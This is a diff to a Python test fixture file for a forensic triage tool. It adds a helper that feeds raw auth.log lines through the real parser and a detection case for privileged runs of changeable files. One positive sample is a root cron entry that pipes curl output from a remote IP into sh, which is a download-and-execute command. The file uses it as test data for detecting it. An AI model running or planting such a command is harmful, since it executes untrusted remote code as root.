@@ -291,6 +291,29 @@ def shell_history(command: str, *, user: str = "alice", at: str = "") -> dict[st
     }
 
 
+def auth_log(line: str) -> dict[str, object]:
+    """auth.log 원문 한 줄을 **실제 파서에 통과시킨다**(linux.py:573-613).
+
+    값을 손으로 적으면 정규식이 그 줄을 못 읽어도 규칙 테스트는 통과한다 — 그러면
+    제품은 아무것도 안 잡는다."""
+    from rapidtriage.artifacts.linux import auth_log_risk_flags, parse_auth_log_line
+
+    parsed = parse_auth_log_line(line)
+    assert parsed, f"auth.log 파서가 이 줄을 못 읽는다: {line}"
+    return {
+        "kind": "linux-system",
+        "row": {
+            "artifact_type": "linux-auth-log-event",
+            "path": "/var/log/auth.log",
+            "details": {
+                "source_path": "/var/log/auth.log",
+                **parsed,
+                "risk_flags": auth_log_risk_flags(parsed),
+            },
+        },
+    }
+
+
 def history(command: str, at: str) -> dict[str, object]:
     return {
         "kind": "windows-execution",
@@ -641,6 +664,32 @@ CASES = {
                 shell_history("git status"),
                 shell_history("sudo apt-get install -y nginx", user="bob"),
                 shell_history("ls -al /var/log"),
+            ],
+            "flagged": [],
+        },
+    },
+    "antiforensics.privileged_run_of_something_changeable": {
+        # sudo 와 CRON 줄. 원문을 실제 파서에 통과시킨다.
+        "positive": {
+            "rows": [
+                auth_log(
+                    "Mar  2 11:04:12 host sudo:  alice : TTY=pts/0 ; PWD=/home/alice ; "
+                    "USER=root ; COMMAND=/tmp/setup.sh"
+                ),
+                auth_log("Mar  2 03:00:01 host CRON[2841]: (root) CMD (curl http://198.51.100.9/p | sh)"),
+            ],
+            "flagged": [0, 1],
+        },
+        # 평범한 sudo·CRON, 그리고 명령이 아예 없는 줄(로그인 성공·실패).
+        "negative": {
+            "rows": [
+                auth_log(
+                    "Mar  2 09:12:40 host sudo:  bob : TTY=pts/1 ; PWD=/etc ; USER=root ; "
+                    "COMMAND=/usr/bin/systemctl restart nginx"
+                ),
+                auth_log("Mar  2 06:25:01 host CRON[1120]: (root) CMD (/usr/sbin/logrotate /etc/logrotate.conf)"),
+                auth_log("Mar  2 08:00:03 host sshd[991]: Accepted password for alice from 10.0.0.5 port 51233 ssh2"),
+                auth_log("Mar  2 08:01:11 host sshd[992]: Failed password for bob from 10.0.0.7 port 51240 ssh2"),
             ],
             "flagged": [],
         },
